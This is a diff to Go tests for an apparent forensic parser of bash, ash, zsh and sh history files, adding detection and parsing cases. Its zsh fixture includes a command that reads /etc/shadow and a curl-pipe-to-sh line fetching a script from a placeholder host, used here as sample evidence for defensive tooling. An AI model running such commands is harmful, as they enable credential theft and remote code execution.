@@ -24,12 +24,17 @@ func writeFile(t *testing.T, name, body string) string {
 
 func TestDetect_OnlyTheShellHistoryName(t *testing.T) {
 	p := New()
-	for _, ok := range []string{".bash_history", "root/.bash_history", `[root]\root\.bash_history`, "home/alice/.BASH_HISTORY"} {
+	for _, ok := range []string{
+		".bash_history", "root/.bash_history", `[root]\root\.bash_history`, "home/alice/.BASH_HISTORY",
+		".ash_history", "root/.ash_history",
+		".zsh_history", "root/.zsh_history",
+		".sh_history", "root/.sh_history",
+	} {
 		if !p.Detect(ok) {
 			t.Errorf("Detect(%q) = false, want true", ok)
 		}
 	}
-	for _, no := range []string{"bash_history.txt", "history", ".zsh_history", "ConsoleHost_history.txt", ".bash_history.bak"} {
+	for _, no := range []string{"bash_history.txt", "history", "ConsoleHost_history.txt", ".bash_history.bak", ".ash_history.bak", ".zsh_history.old"} {
 		if p.Detect(no) {
 			t.Errorf("Detect(%q) = true, want false", no)
 		}
@@ -209,5 +214,53 @@ func TestReal_RootBashHistory(t *testing.T) {
 	if res.Events[0].CommandLine != "msfconsole" || res.Events[len(res.Events)-1].CommandLine != "pwd" {
 		t.Errorf("first/last command = %q / %q, want msfconsole / pwd",
 			res.Events[0].CommandLine, res.Events[len(res.Events)-1].CommandLine)
+	}
+}
+
+func TestParse_AshZshAndShHistoryVariants(t *testing.T) {
+	// Ash history (Alpine / BusyBox)
+	ashRes, err := New().ParseWithContext(writeFile(t, ".ash_history", "id\nwhoami\n"), parsers.ParseContext{EvidencePath: "root/.ash_history"})
+	if err != nil {
+		t.Fatal(err)
+	}
+	if len(ashRes.Events) != 2 {
+		t.Fatalf("ash events = %d, want 2", len(ashRes.Events))
+	}
+	if ashRes.Events[0].ProcessName != "ash" || ashRes.Events[0].User != "root" || !ashRes.Events[0].Timestamp.IsZero() {
+		t.Errorf("ash event 0 = %+v", ashRes.Events[0])
+	}
+	if !strings.Contains(ashRes.Events[0].Extra["timestamp_basis"], "ash history") || !strings.Contains(ashRes.Events[0].Extra["records_execution"], "ash writes") {
+		t.Errorf("ash metadata = %v", ashRes.Events[0].Extra)
+	}
+
+	// Zsh extended history format + plain zsh line
+	zshBody := ": 1735450800:0;cat /etc/shadow\n: 1735450865:12;curl -s https://example.invalid/run.sh | sh\nplain_cmd\n"
+	zshRes, err := New().ParseWithContext(writeFile(t, ".zsh_history", zshBody), parsers.ParseContext{EvidencePath: "root/.zsh_history"})
+	if err != nil {
+		t.Fatal(err)
+	}
+	if len(zshRes.Events) != 3 {
+		t.Fatalf("zsh events = %d, want 3", len(zshRes.Events))
+	}
+	e0 := zshRes.Events[0]
+	if e0.ProcessName != "zsh" || e0.CommandLine != "cat /etc/shadow" || !e0.Timestamp.Equal(time.Unix(1735450800, 0).UTC()) || e0.Extra["timestamp_known"] != "true" || e0.Extra["elapsed_seconds"] != "0" {
+		t.Errorf("zsh extended event 0 = %+v", e0)
+	}
+	e1 := zshRes.Events[1]
+	if e1.CommandLine != "curl -s https://example.invalid/run.sh | sh" || !e1.Timestamp.Equal(time.Unix(1735450865, 0).UTC()) || e1.Extra["elapsed_seconds"] != "12" {
+		t.Errorf("zsh extended event 1 = %+v", e1)
+	}
+	e2 := zshRes.Events[2]
+	if e2.CommandLine != "plain_cmd" || !e2.Timestamp.IsZero() || e2.Extra["timestamp_known"] != "false" {
+		t.Errorf("zsh plain event 2 = %+v", e2)
+	}
+
+	// Sh history
+	shRes, err := New().Parse(writeFile(t, ".sh_history", "uname -a\n"))
+	if err != nil {
+		t.Fatal(err)
+	}
+	if len(shRes.Events) != 1 || shRes.Events[0].ProcessName != "sh" {
+		t.Errorf("sh event = %+v", shRes.Events)
 	}
 }
